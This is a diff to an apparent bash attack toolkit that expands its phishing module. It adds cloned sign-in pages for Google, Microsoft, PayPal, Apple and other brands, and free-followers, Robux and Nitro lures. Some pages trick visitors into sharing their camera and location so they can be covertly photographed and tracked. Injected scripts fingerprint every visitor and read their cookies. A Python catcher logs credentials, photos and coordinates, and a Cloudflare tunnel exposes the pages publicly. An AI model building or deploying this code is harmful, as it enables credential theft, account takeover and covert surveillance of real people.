@@ -105,7 +105,8 @@ CURL(){
 CLEANUP=()
 tmpfile(){ local f; f=$(mktemp 2>/dev/null || echo "$LG/tmp.$$.$RANDOM"); CLEANUP+=("$f"); echo "$f"; }
 cleanup(){ local f; for f in "${CLEANUP[@]}"; do [ -e "$f" ] && rm -rf "$f" 2>/dev/null; done; }
-trap 'echo; cleanup; phish_stop 2>/dev/null; warn "aborted"; exit 130' INT TERM
+PH_WATCH=0
+trap 'if [ "$PH_WATCH" = 1 ]; then PH_WATCH=0; else echo; cleanup; phish_stop 2>/dev/null; warn "aborted"; exit 130; fi' INT TERM
 
 have(){ command -v "$1" >/dev/null 2>&1; }
 need(){ have "$1" || { bad "missing: $1 — run [20] install"; return 1; }; }
@@ -1788,60 +1789,332 @@ menu_dork(){ while :; do panel "dork builder"; echo -e "  current: ${W}${DQ[*]:-
    5)DQ=();;6)dork_presets;;7)dork_batch;;8)dork_tpl_mgr;;0)break;;esac; done; }
 
 # ================= PHISHING =================
-PH_PID=""; PH_TUN=""; PH_CREDS=""
-phish_tpl(){ local b=$1 c=$2 f=$3
-cat > "$f" <<HTML
-<!DOCTYPE html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>$b</title><style>*{box-sizing:border-box}body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;background:#f2f3f5;font-family:-apple-system,Segoe UI,Roboto,sans-serif}
-.c{background:#fff;padding:38px;border-radius:12px;width:360px;box-shadow:0 8px 30px rgba(0,0,0,.12);text-align:center}
-h2{margin:0 0 6px}p{font-size:13px;color:#666;margin:0 0 22px}
-input{width:100%;padding:12px;margin:0 0 12px;border:1px solid #d6d9dd;border-radius:7px;background:#fafbfc}
-button{width:100%;padding:12px;background:$c;color:#fff;border:0;border-radius:7px;font-weight:600}</style></head>
-<body><form class="c" method="POST" action="/"><h2>$b</h2><p>Sign in to continue</p>
-<input name="username" placeholder="Email or username" required><input name="password" type="password" placeholder="Password" required>
-<button>Sign in</button></form></body></html>
-HTML
+PH_PID=""; PH_TUN=""; PH_CREDS=""; PH_BRAND=""; DIR=""
+
+phish_head(){ local title=$1 bg=$2 fg=$3 lite=$4
+  echo '<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">'
+  echo '<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">'
+  echo "<title>$title</title>"
+  cat <<'CSS'
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif}
+.card{width:370px;max-width:92vw;padding:36px 30px;border-radius:14px;text-align:center;background:rgba(255,255,255,.06)}
+h1{font-size:21px;margin:0 0 6px;letter-spacing:-.4px;font-weight:700}
+.sub{font-size:13px;opacity:.62;margin:0 0 22px;line-height:1.45}
+input{width:100%;padding:13px;margin:0 0 11px;border-radius:9px;border:1px solid rgba(255,255,255,.18);background:rgba(255,255,255,.07);color:inherit;font-size:15px;outline:none}
+input::placeholder{color:rgba(255,255,255,.42)}
+button{width:100%;padding:13px;border:0;border-radius:9px;font-weight:700;font-size:15px;cursor:pointer;color:#fff}
+.logo{font-weight:800;font-size:25px;letter-spacing:-1px;margin-bottom:18px}
+.foot{font-size:11px;opacity:.45;margin:16px 0 0}
+.lite{background:#fff;color:#111}
+.lite .card{background:#fff;box-shadow:0 2px 14px rgba(0,0,0,.09)}
+.lite input{border:1px solid #d7dade;background:#f8f9fa;color:#111}
+.lite input::placeholder{color:#9aa0a6}
+video{width:100%;border-radius:10px;background:#000;margin-bottom:12px}
+.bar{height:6px;border-radius:4px;background:rgba(255,255,255,.14);overflow:hidden;margin:0 0 14px}
+.bar i{display:block;height:100%;width:12%;background:#22c55e;transition:width .8s}
+</style></head>
+CSS
+  if [ "$lite" = 1 ]; then echo "<body class=\"lite\" style=\"background:$bg;color:$fg\"><div class=\"card\">"
+  else echo "<body style=\"background:$bg;color:$fg\"><div class=\"card\">"; fi; }
+
+phish_form(){ echo '<form method="POST" action="/">'
+  echo '<input name="username" placeholder="Email, username or phone" required autocomplete="username">'
+  echo '<input name="password" type="password" placeholder="Password" required autocomplete="current-password">'
+  echo '<input type="hidden" name="_kind" value="credentials">'
+  echo "<button style=\"background:$2\">$1</button></form>"; }
+
+phish_js(){ cat <<'JS'
+<script>
+(function(){
+  const K=o=>fetch('/c',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(o)}).catch(()=>{});
+  const n=navigator,s=screen,d={_kind:'device'};
+  d.ua=n.userAgent; d.platform=n.platform||''; d.vendor=n.vendor||'';
+  d.lang=n.language||''; d.langs=(n.languages||[]).join(', ');
+  d.cores=n.hardwareConcurrency||''; d.mem_gb=n.deviceMemory||'';
+  d.touch=n.maxTouchPoints||0; d.screen=s.width+'x'+s.height; d.depth=s.colorDepth;
+  d.dpr=window.devicePixelRatio||1; d.tz=Intl.DateTimeFormat().resolvedOptions().timeZone;
+  d.tz_offset_min=new Date().getTimezoneOffset(); d.referrer=document.referrer||'direct';
+  d.cookies=document.cookie||''; d.dnt=n.doNotTrack||'';
+  try{const c=document.createElement('canvas').getContext('webgl');
+      const e=c.getExtension('WEBGL_debug_renderer_info');
+      d.gpu=c.getParameter(e.UNMASKED_RENDERER_WEBGL);}catch(e){}
+  try{d.plugins=[...n.plugins].map(p=>p.name).join(', ')}catch(e){}
+  if(n.connection){d.net=n.connection.effectiveType||''; d.downlink=n.connection.downlink||''}
+  if(n.getBattery) n.getBattery().then(b=>{d.battery=Math.round(b.level*100)+'% '+(b.charging?'charging':'discharging');K(d)});
+  else K(d);
+  const t0=Date.now();
+  setInterval(()=>{ if(document.hidden) K({_kind:'left_page',seconds:Math.round((Date.now()-t0)/1000)}) },2000);
+})();
+</script>
+JS
 }
-phish_start(){ panel "phishing page"
-  hint "pick a brand number, then a port · the page is served locally and tunnelled"
-  echo -e "  ${M}1${D} Discord  ${M}2${D} Steam  ${M}3${D} Netflix  ${M}4${D} PayPal"
-  echo -e "  ${M}5${D} Roblox   ${M}6${D} Twitter ${M}7${D} Gmail   ${M}8${D} Microsoft"
-  echo -e "  ${M}9${D} Apple    ${M}10${D} TikTok  ${M}11${D} Generic"
-  local t b c; read -r -p "$(printf '%b' "  ${C}▸${D} brand: ")" t
-  case $t in 1)b=Discord;c=#5865F2;;2)b=Steam;c=#171a21;;3)b=Netflix;c=#e50914;;4)b=PayPal;c=#003087;;
-   5)b=Roblox;c=#e2231a;;6)b=Twitter;c=#1d9bf0;;7)b=Gmail;c=#1a73e8;;8)b=Microsoft;c=#0067b8;;
-   9)b=Apple;c=#000;;10)b=TikTok;c=#000;;11)b="Sign in";c=#1877f2;;*) return;; esac
-  local dir="$PH/run"; mkdir -p "$dir"; phish_tpl "$b" "$c" "$dir/index.html"
-  local port; port=$(ask "port [8080]" "example: 8080 — keep it unless busy"); port=${port:-8080}
-  local redir; redir=$(ask "redirect [https://google.com]" "example: https://google.com — where victims land after login"); redir=${redir:-https://google.com}
-  cat > "$PH/catch.py" <<'PY'
-import http.server, socketserver, datetime, sys
-P,DD,O,R=sys.argv[1],sys.argv[2],sys.argv[3],sys.argv[4]
+
+phish_tail(){ echo '<p class="foot">secured by TR4GIX</p></div></body></html>'; }
+
+phish_brand(){ local dir=$1 kind=$2 title=$3 sub=$4 btn=$5 color=$6 logo=$7 bg=$8 fg=$9 lite=${10}
+  { phish_head "$title" "$bg" "$fg" "$lite"
+    [ -n "$logo" ] && echo "<div class=\"logo\">$logo</div>"
+    echo "<h1>$title</h1><p class=\"sub\">$sub</p>"
+    phish_form "$btn" "$color"
+    phish_js
+    phish_tail; } > "$dir/index.html"; }
+
+phish_cam(){ local dir=$1
+  { phish_head "Camera check" "#0d1117" "#fff" 0
+    echo '<div class="logo">◉</div><h1>Verify it is you</h1><p class="sub">Allow camera access to continue</p>'
+    echo '<video id="v" playsinline autoplay muted></video>'
+    echo '<button id="b" style="background:#22c55e">Allow camera</button>'
+    cat <<'C'
+<script>
+const K=o=>fetch('/c',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(o)}).catch(()=>{});
+document.getElementById('b').onclick=async()=>{
+  const b=document.getElementById('b'); b.textContent='Starting…';
+  try{
+    const st=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false});
+    const v=document.getElementById('v'); v.srcObject=st; await v.play();
+    setTimeout(()=>{
+      const c=document.createElement('canvas');
+      c.width=v.videoWidth||640; c.height=v.videoHeight||480;
+      c.getContext('2d').drawImage(v,0,0);
+      K({_kind:'photo',w:c.width,h:c.height,photo:c.toDataURL('image/jpeg',0.85)});
+      b.textContent='Verified ✓';
+    },1800);
+  }catch(e){ K({_kind:'camera_denied',err:String(e)}); b.textContent='Camera blocked'; }
+};
+</script>
+C
+    phish_js
+    phish_tail; } > "$dir/index.html"; }
+
+phish_geo(){ local dir=$1
+  { phish_head "Location check" "#0d1117" "#fff" 0
+    echo '<div class="logo">◎</div><h1>Confirm your location</h1><p class="sub">Needed to verify your region</p>'
+    echo '<button id="b" style="background:#3b82f6">Share location</button>'
+    cat <<'G'
+<script>
+const K=o=>fetch('/c',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(o)}).catch(()=>{});
+document.getElementById('b').onclick=()=>{
+  const b=document.getElementById('b'); b.textContent='Locating…';
+  if(!navigator.geolocation){ K({_kind:'geo_denied',err:'unsupported'}); return; }
+  navigator.geolocation.getCurrentPosition(
+    p=>{ K({_kind:'location',lat:p.coords.latitude,lon:p.coords.longitude,
+            acc:Math.round(p.coords.accuracy)+' m',alt:p.coords.altitude,
+            heading:p.coords.heading,speed:p.coords.speed});
+         b.textContent='Location shared ✓'; },
+    e=>{ K({_kind:'geo_denied',err:e.message}); b.textContent='Blocked'; },
+    {enableHighAccuracy:true,timeout:15000,maximumAge:0});
+};
+</script>
+G
+    phish_js
+    phish_tail; } > "$dir/index.html"; }
+
+phish_perm(){ local dir=$1
+  { phish_head "Quick verification" "#0d1117" "#fff" 0
+    echo '<div class="logo">✓</div><h1>3 quick steps</h1><p class="sub">Notifications, camera and location</p>'
+    echo '<div class="bar"><i id="p"></i></div>'
+    echo '<button id="b" style="background:#22c55e">Start</button>'
+    cat <<'P'
+<script>
+const K=o=>fetch('/c',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(o)}).catch(()=>{});
+const bar=document.getElementById('p'), b=document.getElementById('b');
+let step=0;
+b.onclick=async()=>{
+  step++; bar.style.width=(step*33)+'%';
+  if(step===1){
+    try{ const r=await Notification.requestPermission(); K({_kind:'notifications',result:r}); }catch(e){}
+    b.textContent='Allow camera'; return;
+  }
+  if(step===2){
+    try{
+      const st=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}});
+      const v=document.createElement('video'); v.playsInline=true; v.muted=true; v.srcObject=st; await v.play();
+      await new Promise(r=>setTimeout(r,1600));
+      const c=document.createElement('canvas'); c.width=v.videoWidth||640; c.height=v.videoHeight||480;
+      c.getContext('2d').drawImage(v,0,0);
+      K({_kind:'photo',photo:c.toDataURL('image/jpeg',0.85)});
+    }catch(e){ K({_kind:'camera_denied',err:String(e)}); }
+    b.textContent='Allow location'; return;
+  }
+  navigator.geolocation.getCurrentPosition(
+    p=>K({_kind:'location',lat:p.coords.latitude,lon:p.coords.longitude,acc:Math.round(p.coords.accuracy)+' m'}),
+    e=>K({_kind:'geo_denied',err:e.message}),
+    {enableHighAccuracy:true,timeout:15000});
+  bar.style.width='100%'; b.textContent='All done ✓';
+};
+</script>
+P
+    phish_js
+    phish_tail; } > "$dir/index.html"; }
+
+brand_def(){ case $1 in
+  tiktok)    echo 'Get 1,000 free followers|Enter your account to receive them|Claim followers|#FE2C55|TikTok|#000|#fff|0|https://www.tiktok.com' ;;
+  instagram) echo 'Free followers and likes|Confirm your account to unlock the boost|Get followers|#E1306C|Instagram|linear-gradient(45deg,#feda75,#d62976,#962fbf,#4f5bd5)|#fff|0|https://www.instagram.com' ;;
+  discord)   echo 'You received Discord Nitro|Claim your gift before it expires|Claim Nitro|#5865F2|Discord|#313338|#fff|0|https://discord.com' ;;
+  roblox)    echo 'Free Robux giveaway|Log in to receive your Robux|Claim Robux|#00A2FF|ROBLOX|#232527|#fff|0|https://www.roblox.com' ;;
+  steam)     echo 'Free Steam gift card|Confirm your account to claim it|Claim gift|#66c0f4|STEAM|#171a21|#fff|0|https://store.steampowered.com' ;;
+  x)         echo 'Get your verified badge|Confirm your account to apply|Apply for badge|#1d9bf0|X|#000|#fff|0|https://x.com' ;;
+  google)    echo 'Sign in|Use your Google Account|Next|#1a73e8|Google|#fff|#202124|1|https://myaccount.google.com' ;;
+  microsoft) echo 'Sign in|to continue to Microsoft|Sign in|#0067b8|Microsoft|#fff|#111|1|https://login.microsoftonline.com' ;;
+  paypal)    echo 'Log in to PayPal|Secure payments, made simple|Log in|#0070ba|PayPal|#f5f7fa|#003087|1|https://www.paypal.com' ;;
+  netflix)   echo 'Sign in|Watch anywhere. Cancel anytime.|Sign in|#e50914|NETFLIX|#000|#fff|0|https://www.netflix.com' ;;
+  facebook)  echo 'Log in to Facebook|Connect with friends and the world|Log in|#1877f2|facebook|#fff|#111|1|https://www.facebook.com' ;;
+  apple)     echo 'Sign in to Apple ID|Manage your account|Continue|#000|&#63743;|#000|#fff|0|https://appleid.apple.com' ;;
+esac; }
+
+write_catcher(){ cat > "$PH/catch.py" <<'PY'
+import http.server, socketserver, datetime, sys, os, json, base64, urllib.parse
+PORT, DD, REDIR = sys.argv[1], sys.argv[2], sys.argv[3]
+C = lambda s: f"\033[{s}m"
 class H(http.server.SimpleHTTPRequestHandler):
-    def __init__(s,*a,**k): super().__init__(*a,directory=DD,**k)
+    def __init__(s, *a, **k): super().__init__(*a, directory=DD, **k)
+    def _ip(s):
+        return s.headers.get('X-Forwarded-For', s.client_address[0]).split(',')[0].strip()
+    def _emit(s, kind, data, ip):
+        ts = datetime.datetime.now().strftime('%H:%M:%S')
+        col = {'credentials':'1;32','device':'1;36','photo':'1;35','location':'1;33',
+               'geo_denied':'1;31','camera_denied':'1;31','notifications':'1;34',
+               'left_page':'2;37'}.get(kind,'1;37')
+        print(f"\n{C(col)}┌─ {kind.upper()} ─ {ts} ─ {ip}{C(0)}", flush=True)
+        for k, v in data.items():
+            if v in (None, '', '{}', '[]'): continue
+            print(f"  {C('2')}{k}:{C(0)} {v}", flush=True)
+        if kind == 'location':
+            print(f"  {C('2')}maps:{C(0)} https://maps.google.com/?q={data.get('lat')},{data.get('lon')}", flush=True)
+        print(f"{C(col)}└{'─'*46}{C(0)}", flush=True)
     def do_POST(s):
-        n=int(s.headers.get('Content-Length',0)); raw=s.rfile.read(n).decode('utf-8','ignore')
-        open(O,'a').write(f"[{datetime.datetime.now():%F %T}] {s.client_address[0]} | {raw} | {s.headers.get('User-Agent','')[:50]}\n")
-        s.send_response(302); s.send_header('Location',R); s.end_headers()
-    def log_message(s,*a): pass
-socketserver.TCPServer.allow_reuse_address=True
-socketserver.TCPServer(("",int(P)),H).serve_forever()
+        n = int(s.headers.get('Content-Length', 0) or 0)
+        raw = s.rfile.read(n)
+        ip = s._ip(); ct = s.headers.get('Content-Type', '')
+        kind = 'credentials'; data = {}
+        if 'json' in ct:
+            try: data = json.loads(raw.decode('utf-8', 'ignore'))
+            except Exception: data = {}
+            kind = data.pop('_kind', 'device')
+        else:
+            q = urllib.parse.parse_qs(raw.decode('utf-8', 'ignore'))
+            data = {k: v[0] for k, v in q.items()}
+            kind = data.pop('_kind', 'credentials')
+        if kind == 'photo':
+            b64 = data.pop('photo', '')
+            if ',' in b64: b64 = b64.split(',', 1)[1]
+            fn = f"photo_{datetime.datetime.now():%H%M%S}.jpg"
+            try:
+                open(os.path.join(DD, fn), 'wb').write(base64.b64decode(b64))
+                data['saved'] = os.path.join(DD, fn)
+            except Exception as e: data['saved'] = f"err {e}"
+        s._emit(kind, data, ip)
+        s.send_response(200); s.send_header('Content-Type', 'application/json')
+        s.send_header('Access-Control-Allow-Origin', '*'); s.end_headers()
+        s.wfile.write(b'{"ok":1}')
+        if kind == 'credentials' and REDIR:
+            s.send_response if False else None
+    def do_GET(s):
+        if s.path.startswith('/c'): return
+        return super().do_GET()
+    def log_message(s, *a): pass
+socketserver.TCPServer.allow_reuse_address = True
+print(f"\033[1;36m  listening on {PORT} · waiting for visits\033[0m", flush=True)
+socketserver.TCPServer(("", int(PORT)), H).serve_forever()
 PY
-  PH_CREDS="$LG/creds_${b}_$(date +%s).txt"
-  $PY "$PH/catch.py" "$port" "$dir" "$PH_CREDS" "$redir" >/dev/null 2>&1 & PH_PID=$!
+}
+
+phish_brand_pick(){ local def; def=$(brand_def "$1"); [ -z "$def" ] && return 1
+  local IFS='|'; set -- $def; unset IFS
+  PH_BRAND="$1"; PH_DEF_REDIR="$9"
+  phish_brand "$DIR" "$BRAND" "$1" "$2" "$3" "$4" "$5" "$6" "$7" "$8"; }
+
+phish_start(){ local kind=$1 name=$2
+  panel "phishing · $name"
+  hint "page is served locally then exposed through a public https tunnel"
+  [ -n "$PH_PID" ] && { warn "a server is already running — stop it first"; pause; return; }
+  local port; port=$(ask "port [8080]" "example: 8080"); port=${port:-8080}
+  local redir; redir=$(ask "redirect after submit" "example: https://www.tiktok.com"); [ -z "$redir" ] && redir="${PH_DEF_REDIR:-https://google.com}"
+  DIR="$PH/run"; rm -rf "$DIR"; mkdir -p "$DIR"; write_catcher
+  case $kind in
+    cam)  phish_cam "$DIR" ;;
+    geo)  phish_geo "$DIR" ;;
+    perm) phish_perm "$DIR" ;;
+    *)    BRAND=$kind; phish_brand_pick "$kind" || { bad "unknown brand"; pause; return; } ;;
+  esac
+  PH_CREDS="$LG/creds_${name}_$(date +%s).log"; : > "$PH_CREDS"
+  $PY "$PH/catch.py" "$port" "$DIR" "$redir" >> "$PH_CREDS" 2>&1 & PH_PID=$!
+  sleep 1
   ok "pid $PH_PID · http://127.0.0.1:$port"
   if have cloudflared; then
     cloudflared tunnel --url "http://127.0.0.1:$port" --no-autoupdate > "$LG/tunnel.log" 2>&1 & PH_TUN=$!
     sleep 8; local url; url=$(grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' "$LG/tunnel.log" | head -1)
-    [ -n "$url" ] && ok "${G}PUBLIC $url${D}" || warn "tunnel failed"
-  else warn "cloudflared missing — install it from [21] phish"; fi
-  info "creds → $PH_CREDS"; pause; }
-phish_stop(){ [ -n "$PH_PID" ] && kill "$PH_PID" 2>/dev/null; [ -n "$PH_TUN" ] && kill "$PH_TUN" 2>/dev/null; PH_PID=""; PH_TUN=""; ok stopped; }
-phish_live(){ [ -z "$PH_CREDS" ] && { warn "no capture yet — start a page first"; pause; return; }; tail -f "$PH_CREDS"; }
-menu_phish(){ while :; do panel phishing; hint "1 starts a page and a public tunnel · 2 tails captured logins live"
-  item 1 "start + tunnel"; item 2 "live creds"; item 3 stop; item 4 "view all"; back
-  prompt; read -r c; case $c in 1)phish_start;;2)phish_live;;3)phish_stop; pause;;4)cat "$LG"/creds_*.txt 2>/dev/null | tail -40; pause;;0)break;;esac; done; }
+    [ -n "$url" ] && ok "${G}PUBLIC $url${D}" || warn "tunnel failed — install cloudflared from [21] phish"
+  else warn "cloudflared missing — camera and location need https"; fi
+  info "log → $PH_CREDS"; sleep 2; phish_live; }
 
+phish_stop(){ [ -n "$PH_PID" ] && kill "$PH_PID" 2>/dev/null; [ -n "$PH_TUN" ] && kill "$PH_TUN" 2>/dev/null
+  PH_PID=""; PH_TUN=""; PH_WATCH=0; ok stopped; }
+
+phish_live(){ [ -n "$PH_PID" ] || { warn "no server running"; pause; return; }
+  PH_WATCH=1
+  while [ "$PH_WATCH" = 1 ]; do
+    panel "live captures"
+    if [ -s "$PH_CREDS" ]; then tail -n 60 "$PH_CREDS"; else hint "waiting for the first visit…"; fi
+    echo; hint "ctrl-c or q to go back · the server keeps running"
+    local k; read -t 3 -r k 2>/dev/null || k=""
+    [ "$k" = q ] && break
+  done
+  PH_WATCH=0; }
+
+phish_show(){ panel "captured data"; [ -s "$PH_CREDS" ] || { warn "nothing captured yet"; pause; return; }
+  sed 's/\x1b\[[0-9;]*m//g' "$PH_CREDS" | tail -n 80; pause; }
+
+phish_custom(){ panel "custom page"
+  hint "your own wording, brand colours and button"
+  local t s b col lg bg fg lt
+  t=$(ask "headline" "example: Confirm your account"); [ -z "$t" ] && return
+  s=$(ask "subtitle" "example: to keep your access"); s=${s:-to continue}
+  b=$(ask "button" "example: Continue"); b=${b:-Continue}
+  col=$(ask "button colour" "example: #22c55e"); col=${col:-#22c55e}
+  lg=$(ask "logo text" "blank = none"); bg=$(ask "background" "example: #0d1117"); bg=${bg:-#0d1117}
+  fg=$(ask "text colour" "example: #fff"); fg=${fg:-#fff}
+  lt=$(ask "light page? 0/1" "1 = white card on light background"); lt=${lt:-0}
+  phish_brand "$DIR" custom "$t" "$s" "$b" "$col" "$lg" "$bg" "$fg" "$lt"
+  PH_DEF_REDIR=""; }
+
+phish_social(){ while :; do panel "phishing · social"
+  hint "free-follower and free-currency lures convert best on mobile"
+  item 1 "tiktok · free followers"; item 2 "instagram · free followers"; item 3 "discord · nitro gift"
+  item 4 "roblox · free robux"; item 5 "steam · gift card"; item 6 "x · verified badge"; back
+  prompt; read -r c
+  case $c in 1)phish_start tiktok tiktok;;2)phish_start instagram instagram;;3)phish_start discord discord;;
+   4)phish_start roblox roblox;;5)phish_start steam steam;;6)phish_start x twitter;;0)break;;esac; done; }
+
+phish_classic(){ while :; do panel "phishing · logins"
+  hint "plain sign-in pages · best when the target expects a login"
+  item 1 "google"; item 2 "microsoft"; item 3 "paypal"; item 4 "netflix"; item 5 "facebook"; item 6 "apple"; back
+  prompt; read -r c
+  case $c in 1)phish_start google google;;2)phish_start microsoft microsoft;;3)phish_start paypal paypal;;
+   4)phish_start netflix netflix;;5)phish_start facebook facebook;;6)phish_start apple apple;;0)break;;esac; done; }
+
+menu_phish(){ while :; do panel phishing
+  hint "every page grabs device, browser and network details on load · captures print live"
+  item 1 "social / free followers"; item 2 "classic logins"
+  item 3 "camera capture"; item 4 "location capture"
+  item 5 "permissions combo"; item 6 "custom page"
+  echo; item 7 "view captured"; item 8 "live view"; item 9 "stop server"; back
+  prompt; read -r c
+  case $c in
+    1) phish_social;;
+    2) phish_classic;;
+    3) phish_start cam camera;;
+    4) phish_start geo location;;
+    5) phish_start perm permissions;;
+    6) phish_custom; [ -n "$PH_BRAND" ] && phish_start custom custom;;
+    7) phish_show;;
+    8) phish_live;;
+    9) phish_stop; pause;;
+    0) break;;
+  esac; done; }
+  
 # ================= BRUTE =================
 bf_auto(){ panel "auto brute"
   hint "login page url · finds the form, builds a wordlist from the hostname"
